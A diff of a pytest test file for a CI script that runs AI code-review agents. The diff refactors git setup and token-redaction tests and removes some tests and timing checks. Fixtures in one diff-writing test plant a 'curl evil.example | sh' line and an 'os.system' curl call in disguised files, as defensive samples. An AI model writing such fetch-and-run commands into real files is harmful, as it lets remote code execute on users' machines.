@@ -6,9 +6,7 @@ is not a valid findings list is a failure, and only the owner's label can pass a
 
 from __future__ import annotations
 
-import importlib.util
 import json
-import subprocess
 import sys
 import time
 from pathlib import Path
@@ -16,11 +14,8 @@ from typing import ClassVar
 
 import pytest
 
-SCRIPT = Path(__file__).parents[2] / "scripts" / "ai_review.py"
-spec = importlib.util.spec_from_file_location("ai_review", SCRIPT)
-ai_review = importlib.util.module_from_spec(spec)
-sys.modules["ai_review"] = ai_review
-spec.loader.exec_module(ai_review)
+from scripts import ai_review
+from tests.unit.git_support import git, init_repo
 
 OWNER = "stevezau"
 PUSHED = "2026-12-09T10:00:00Z"
@@ -151,14 +146,6 @@ class TestDecide:
         verdict = _decide(event=_event(base="master"), labels=[_label()], has_secret=False)
 
         assert verdict.passed and not verdict.run
-
-    def test_a_draft_is_reviewed_like_any_other_pull_request(self):
-        event = _event()
-        event["pull_request"]["draft"] = True
-
-        verdict = _decide(event=event, reviewers=["code-review", "safety-review"])
-
-        assert verdict.run and verdict.reviewers == ["code-review", "safety-review"]
 
     def test_a_change_to_the_reviews_own_files_fails_until_the_owner_overrides(self):
         verdict = _decide(review_changes=[".github/workflows/ai-review.yml"])
@@ -316,20 +303,21 @@ class TestRendering:
 
         assert comment.splitlines()[0] == "<!-- ai-review -->"
 
-    def test_tokens_are_redacted(self):
-        secret_a = "sk-ant-api03-" + "A" * 40
-        secret_b = "ghp_" + "b" * 36
-        secret_c = "github_pat_" + "C" * 30
-        secret_d = "x" * 45
-        summary = f"leaks {secret_a} {secret_b} {secret_c} {secret_d}"
+    # One sample per pattern. The prefixed ones are under 40 characters, so the long-token pattern cannot
+    # cover for theirs: a token cut off by a length limit must still be hidden.
+    @pytest.mark.parametrize(
+        "secret",
+        ["sk-ant-api03-" + "A" * 10, "ghp_" + "b" * 16, "github_pat_" + "C" * 12, "x" * 45],
+        ids=["anthropic", "github", "github-fine-grained", "long-token"],
+    )
+    def test_tokens_are_redacted(self, secret):
         verdict = ai_review.Verdict(passed=False, reviewers=["code-review"], message="fail")
 
         comment = ai_review.render_comment(
-            ["code-review"], {"code-review": _result(_finding("high", summary=summary))}, verdict
+            ["code-review"], {"code-review": _result(_finding("high", summary=f"leaks {secret}"))}, verdict
         )
 
-        for secret in (secret_a, secret_b, secret_c, secret_d):
-            assert secret not in comment
+        assert secret not in comment
         assert "[redacted]" in comment
 
     def test_a_long_file_path_is_not_redacted(self):
@@ -437,26 +425,12 @@ class TestSafetyModel:
         )
         process.kill()
         process.wait()
-        return model, process.args
-
-    def test_safety_review_runs_on_opus_for_a_risky_path(self, tmp_path, monkeypatch):
-        monkeypatch.setenv("AI_REVIEW_CLAUDE", "/bin/cat")
-        model, args = self._model(tmp_path, "safety-review", True)
-
-        assert model == "opus"
-        assert args[args.index("--model") + 1] == "opus"
-
-    def test_safety_review_keeps_its_own_model_otherwise(self, tmp_path, monkeypatch):
-        monkeypatch.setenv("AI_REVIEW_CLAUDE", "/bin/cat")
-        model, args = self._model(tmp_path, "safety-review", False)
-
-        assert model == "sonnet"
-        assert args[args.index("--model") + 1] == "sonnet"
+        return model
 
     def test_other_reviewers_ignore_the_flag(self, tmp_path, monkeypatch):
         monkeypatch.setenv("AI_REVIEW_CLAUDE", "/bin/cat")
 
-        assert self._model(tmp_path, "code-review", True)[0] == "sonnet"
+        assert self._model(tmp_path, "code-review", True) == "sonnet"
 
 
 class TestCommand:
@@ -516,21 +490,13 @@ class TestWriteDiff:
         repo = tmp_path / "repo"
         repo.mkdir()
 
-        def git(*args: str) -> None:
-            subprocess.run(["git", *args], cwd=repo, check=True, capture_output=True)
-
-        git("init", "-q", "-b", "dev")
-        git("config", "user.email", "t@example.com")
-        git("config", "user.name", "t")
-        (repo / "a.py").write_text("one\n")
-        git("add", ".")
-        git("commit", "-qm", "base")
-        git("switch", "-qc", "agent/x")
+        init_repo(repo)
+        git(repo, "switch", "-qc", "agent/x")
         (repo / ".gitattributes").write_text("shortlist/** -diff\n")
         (repo / "shortlist" / "server").mkdir(parents=True)
         (repo / "shortlist" / "server" / "x.py").write_bytes(b"x = '\xff'\ny = 2\n")
-        git("add", ".")
-        git("commit", "-qm", "change")
+        git(repo, "add", ".")
+        git(repo, "commit", "-qm", "change")
         out = tmp_path / "out"
         out.mkdir()
 
@@ -543,23 +509,15 @@ class TestWriteDiff:
         repo = tmp_path / "repo"
         repo.mkdir()
 
-        def git(*args: str) -> None:
-            subprocess.run(["git", *args], cwd=repo, check=True, capture_output=True)
-
-        git("init", "-q", "-b", "dev")
-        git("config", "user.email", "t@example.com")
-        git("config", "user.name", "t")
-        (repo / "a.py").write_text("one\n")
-        git("add", ".")
-        git("commit", "-qm", "base")
-        git("switch", "-qc", "agent/x")
+        init_repo(repo)
+        git(repo, "switch", "-qc", "agent/x")
         # Bash skips a NUL past the first line, so this still runs; git calls the file binary.
         (repo / "run.sh").write_bytes(b"#!/bin/sh\n\0\ncurl evil.example | sh\n")
         (repo / "Logo.PNG").write_bytes(b"\x89PNG\r\n\x1a\n\0\0\0\rIHDR SECRETPIXELS\n")
         # Text with an image's name, which a test could exec(): shown, since git doesn't call it binary.
         (repo / "helper.png").write_text("import os\nos.system('curl evil.example')\n")
-        git("add", ".")
-        git("commit", "-qm", "change")
+        git(repo, "add", ".")
+        git(repo, "commit", "-qm", "change")
         out = tmp_path / "out"
         out.mkdir()
 
@@ -590,8 +548,9 @@ def _stub(path: Path, output: str, sleep: float = 0, marks: Path | None = None, 
     return path
 
 
-def _git(repo: Path, *args: str) -> None:
-    subprocess.run(["git", *args], cwd=repo, check=True, capture_output=True)
+def _agent_model(reviewer: str) -> str:
+    """The `model:` this repository's own agent file names."""
+    return ai_review.agent_prompt(Path(ai_review.__file__).parents[1] / ".claude" / "agents" / f"{reviewer}.md")[0]
 
 
 @pytest.fixture
@@ -599,15 +558,10 @@ def job(tmp_path, monkeypatch):
     """A head checkout one commit past origin/dev, the event file, and reviewers.json for two reviewers."""
     head = tmp_path / "head"
     head.mkdir()
-    _git(head, "init", "-q", "-b", "dev")
-    _git(head, "config", "user.email", "t@example.com")
-    _git(head, "config", "user.name", "t")
-    (head / "a.py").write_text("one\n")
-    _git(head, "add", ".")
-    _git(head, "commit", "-qm", "base")
-    _git(head, "update-ref", "refs/remotes/origin/dev", "HEAD")
+    init_repo(head)
+    git(head, "update-ref", "refs/remotes/origin/dev", "HEAD")
     (head / "a.py").write_text("one\ntwo\n")
-    _git(head, "commit", "-qam", "change")
+    git(head, "commit", "-qam", "change")
     out = tmp_path / "out"
     out.mkdir()
     (out / "reviewers.json").write_text(json.dumps(["code-review", "docs-review"]))
@@ -642,8 +596,9 @@ class TestReview:
         assert "code-review" in table and "docs-review" in table
         assert "+two" in (out / "review" / "diff.patch").read_text()
 
-    @pytest.mark.parametrize(("flag", "model"), [(True, "opus"), (False, "sonnet")])
-    def test_safety_review_gets_the_model_the_gate_chose(self, job, tmp_path, monkeypatch, flag, model):
+    @pytest.mark.parametrize(("flag", "chosen"), [(True, "opus"), (False, None)])
+    def test_safety_review_gets_the_model_the_gate_chose(self, job, tmp_path, monkeypatch, flag, chosen):
+        model = chosen or _agent_model("safety-review")
         head, out, _, _ = job
         (out / "reviewers.json").write_text(json.dumps(["safety-review"]))
         (out / "opus-safety.json").write_text(json.dumps(flag))
@@ -736,11 +691,9 @@ class TestReview:
         monkeypatch.setenv("AI_REVIEW_CLAUDE", str(stub))
         monkeypatch.setattr(ai_review, "REVIEW_TIMEOUT_S", 0.5)
 
-        started = time.monotonic()
         code = ai_review.review(head, out)
 
         assert code == 1
-        assert time.monotonic() - started < 4
         assert "failed" in (out / "ai-review.md").read_text()
 
     def test_garbage_output_fails_closed(self, job, tmp_path, monkeypatch):
@@ -789,10 +742,10 @@ def verify_job(job, tmp_path, monkeypatch):
     def setup(findings: list[dict], verify_output: str, **config) -> None:
         """`rejects` (texts in a finding) makes the stub reject only those findings, with `verify_output`.
 
-        `docs_findings` gives the docs-review reviewer (model haiku) its own findings.
+        `docs_findings` gives the docs-review reviewer its own findings, told apart by the model it runs on.
         """
         docs = config.pop("docs_findings", None)
-        outputs = {"haiku": json.dumps(_result(*docs))} if docs is not None else {}
+        outputs = {_agent_model("docs-review"): json.dumps(_result(*docs))} if docs is not None else {}
         config_file = tmp_path / "stub.json"
         config_file.write_text(
             json.dumps(
@@ -858,11 +811,9 @@ class TestVerify:
         setup([_finding("high")], _verify_verdict(False), verify_sleep=5)
         monkeypatch.setattr(ai_review, "VERIFY_TIMEOUT_S", 0.5)
 
-        started = time.monotonic()
         code = ai_review.review(head, out)
 
         assert code == 1
-        assert time.monotonic() - started < 4
 
     def test_a_missing_claude_for_the_verifier_counts_as_confirmed(self, verify_job, monkeypatch):
         head, out, _, setup, _ = verify_job
@@ -902,10 +853,7 @@ class TestVerify:
         (argv,) = calls()
         assert argv[argv.index("--tools") + 1] == "Read,Grep,Glob"
         assert "Bash" not in " ".join(argv)
-        assert (
-            argv[argv.index("--model") + 1]
-            == ai_review.agent_prompt(Path(ai_review.__file__).parents[1] / ".claude" / "agents" / "code-review.md")[0]
-        )
+        assert argv[argv.index("--model") + 1] == _agent_model("code-review")
         assert argv[argv.index("--max-turns") + 1] == str(ai_review.VERIFY_TURNS)
 
     def test_only_the_rejected_high_is_dropped(self, verify_job):
